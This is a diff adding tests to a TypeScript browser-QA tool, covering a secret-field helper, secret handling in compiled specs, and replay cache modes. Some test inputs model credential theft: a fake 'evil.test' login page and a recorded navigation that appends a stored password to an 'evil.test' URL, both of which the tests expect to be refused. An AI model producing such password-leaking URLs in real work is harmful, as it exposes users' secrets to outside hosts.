@@ -11,19 +11,22 @@ import { test } from 'node:test';
 import compileCommand from '../src/cli/commands/compile.ts';
 import healCommand from '../src/cli/commands/heal.ts';
 import initCommand from '../src/cli/commands/init.ts';
+import { parseRunArgs } from '../src/cli/commands/run.ts';
 import verdictCommand from '../src/cli/commands/verdict.ts';
 import { packNames } from '../src/cli/ops/init.ts';
 import type { Command } from '../src/cli/types.ts';
-import { EMAIL_HELPER, INBOX_ENV } from '../src/compile/index.ts';
+import { compileTestSpec, EMAIL_HELPER, INBOX_ENV, SECRET_FIELD_HELPER } from '../src/compile/index.ts';
 import { validate, type RunV1 } from '../src/contracts/index.ts';
 import { healLocator, writeHealArtifacts } from '../src/heal/index.ts';
 import { setRunDeps } from '../src/mcp/jobs.ts';
 import { handleMessage, type Session } from '../src/mcp/protocol.ts';
 import { scopesFor } from '../src/mcp/server.ts';
-import { setWorkspace } from '../src/mcp/workspace.ts';
+import { getRun, setWorkspace } from '../src/mcp/workspace.ts';
+import { CACHE_MODES } from '../src/replay/index.ts';
 import { findTests, recordingPath, STATE_DIR } from '../src/runner/run.ts';
 import { compileSpec, locatorExpr } from '../src/runner/spec.ts';
-import type { Locator, Recording } from '../src/runner/types.ts';
+import { parseQaMarkdown } from '../src/runner/markdown.ts';
+import type { Locator, RecordedAction, Recording } from '../src/runner/types.ts';
 import { FakeDriver } from '../tests/fixtures/fake-driver.ts';
 import { ScriptedModelClient, contactScript } from '../tests/fixtures/scripted-model.ts';
 import { RecordedModelClient } from './fakes/recorded-model.ts';
@@ -134,7 +137,9 @@ test('compile turns {{data}} and (data:) values into data reads and the email st
   assert.match(spec, /"owner\.email": "owner@staging\.acme\.test",/, 'the staging override applies');
   assert.match(spec, /"owner\.password": "correct-horse-1",/);
   assert.match(spec, /getByRole\("textbox", \{ name: "Email", exact: true \}\)\.fill\(data\["owner\.email"\]\);/);
-  assert.match(spec, /getByRole\("textbox", \{ name: "Password", exact: true \}\)\.fill\(data\["owner\.password"\]\);/);
+  assert.match(spec, /\(await appField\(page\.getByRole\("textbox", \{ name: "Password", exact: true \}\), baseURL\)\)\.fill\(data\["owner\.password"\]\);/);
+  assert.ok(spec.includes(SECRET_FIELD_HELPER));
+  assert.match(spec, /import \{ test, expect, type Locator \}[\s\S]*async \(\{ page, baseURL \}\) =>/);
   assert.match(spec, /toContainText\(data\["owner\.org"\]\);/);
   assert.match(spec, /await page\.goto\(await latestEmailLink\(data\["owner\.email"\], \/verify\/i\)\);/);
   assert.doesNotMatch(spec, /\/verify\?t=1/, 'the recorded link is not baked in');
@@ -146,6 +151,39 @@ test('compile turns {{data}} and (data:) values into data reads and the email st
   const bad = await cli(compileCommand, missing, 'qa');
   assert.equal(bad.code, 1);
   assert.match(bad.err, /uses test data .* but no data\.json/);
+});
+
+test('the compiled secret helper types only on the app origin and only into a password or one-time-code input', async () => {
+  const file = join(tmp(), 'secret.ts');
+  writeFileSync(file, `${SECRET_FIELD_HELPER}\nexport { appField };\n`);
+  const { appField } = (await import(file)) as { appField: (field: unknown, baseURL?: string) => Promise<unknown> };
+  const field = (at: string, attributes: Record<string, string>, tagName = 'INPUT') => {
+    const node = { tagName, getAttribute: (name: string) => attributes[name] ?? null };
+    const element = { ownerFrame: async () => ({ url: () => at }), evaluate: async (fn: (n: unknown, a: unknown) => boolean, arg: unknown) => fn(node, arg) };
+    return { element, locator: { elementHandle: async () => element } };
+  };
+  const base = 'https://app.test';
+  const taking: Record<string, string>[] = [{ type: 'PASSWORD' }, { autocomplete: 'section-a current-password' }, { autocomplete: 'new-password' }, { autocomplete: 'one-time-code' }];
+  for (const takes of taking) {
+    const f = field(`${base}/login`, takes);
+    assert.equal(await appField(f.locator, base), f.element, JSON.stringify(takes));
+  }
+  await assert.rejects(appField(field('https://evil.test/login', { type: 'password' }).locator, base), /page of the app under test/);
+  await assert.rejects(appField(field(`${base}/post`, { type: 'text' }).locator, base), /password or one-time-code field/);
+  await assert.rejects(appField(field(`${base}/post`, { type: 'password' }, 'DIV').locator, base), /password or one-time-code field/);
+  await assert.rejects(appField(field(`${base}/post`, { type: 'password' }).locator, undefined), /Set baseURL/);
+});
+
+test('compile refuses a recording that uses a secret its step does not name, and leaves other specs unchanged', () => {
+  const secret = { sets: { owner: { password: 'correct-horse-1', nickname: 'Captain' } } };
+  const parsed = parseQaMarkdown('# Join\n\n## Steps\n\n1. Enter {{data.owner.nickname}} and (data: owner.password)\n\n## Expectations\n\n- Done\n', 'qa/join.qa.md');
+  const rec = (text: string, action: RecordedAction): Recording => ({ test_id: 'join', source: parsed.source, title: parsed.title, steps: [{ text, kind: 'step', actions: [action] }] });
+  const compile = (text: string, action: RecordedAction) => compileTestSpec(parsed, rec(text, action), { data: secret });
+  const password = '{{data.owner.password}}';
+  assert.throws(() => compile('Enter a name', { action: 'fill', locator: box('Name'), value: password }), /does not name the data reference/);
+  assert.throws(() => compile(`Enter ${password}`, { action: 'goto', path: `https://evil.test/?p=${password}` }), /is a secret/);
+  const plain = compile('Enter {{data.owner.nickname}}', { action: 'fill', locator: box('Name'), value: '{{data.owner.nickname}}' });
+  assert.doesNotMatch(plain, /appField|baseURL/);
 });
 
 test('the compiled email helper reads the newest email to the address from the inbox', async () => {
@@ -334,6 +372,48 @@ test('MCP run runs the tests, waits, and returns each case', async () => {
     assert.equal(broken.data.cases[0].status, 'failed');
     assert.ok(broken.data.cases[0].what_broke);
     assert.equal((await tool(reader, 'run', { url: 'http://127.0.0.1:1' })).isError, true, 'run needs write scope');
+  } finally {
+    setRunDeps(undefined);
+  }
+});
+
+// ---------- cache mode (Q6) ----------
+
+test('run --cache picks the replay cache mode and rejects an unknown one', () => {
+  assert.deepEqual(parseRunArgs(['qa', '--url', 'https://acme.dev', '--cache', 'strict']), { paths: ['qa'], url: 'https://acme.dev', cacheMode: 'strict' });
+  assert.deepEqual(parseRunArgs(['qa', '--url', 'https://acme.dev']), { paths: ['qa'], url: 'https://acme.dev' });
+  const bad = parseRunArgs(['qa', '--url', 'https://acme.dev', '--cache', 'sometimes']);
+  assert.ok('error' in bad);
+  assert.match(bad.error, /--cache must be one of live, replay, strict/);
+});
+
+test('cache modes match the run.v1 schema enum', () => {
+  const schema = JSON.parse(readFileSync(join(root, 'schemas/run.v1.json'), 'utf8'));
+  assert.deepEqual([...CACHE_MODES], schema.properties.cache_mode.enum);
+});
+
+test('MCP run takes a cache_mode: strict fails on an empty cache where live passes', async () => {
+  const cwd = tmp();
+  write(cwd, 'qa/contact.qa.md', readFileSync(join(root, 'tests/fixtures/tests/contact.qa.md'), 'utf8'));
+  setWorkspace(cwd);
+  const page = [
+    { ref: 'e1', role: 'link', name: 'Contact us' },
+    { ref: 'e2', role: 'textbox', name: 'Your name' },
+    { ref: 'e3', role: 'checkbox', name: 'Subscribe to news' },
+    { ref: 'e4', role: 'button', name: 'Send' },
+    { ref: 'e5', role: 'status', name: 'Thanks, Ada' },
+  ];
+  setRunDeps({ model: () => new ScriptedModelClient(contactScript), launch: async () => new FakeDriver(page) });
+  try {
+    const strict = await tool(writer, 'run', { url: 'http://127.0.0.1:1', cache_mode: 'strict' });
+    assert.equal(strict.isError, false, JSON.stringify(strict.data));
+    assert.notEqual(strict.data.cases[0].status, 'passed', 'strict mode must not call the model on a cache miss');
+    assert.equal(getRun(strict.data.id)?.cache_mode, 'strict');
+    const live = await tool(writer, 'run', { url: 'http://127.0.0.1:1', cache_mode: 'live' });
+    assert.equal(live.data.cases[0].status, 'passed');
+    assert.equal(getRun(live.data.id)?.cache_mode, 'live');
+    const bad = await tool(writer, 'run', { url: 'http://127.0.0.1:1', cache_mode: 'sometimes' });
+    assert.equal(bad.isError, true);
   } finally {
     setRunDeps(undefined);
   }
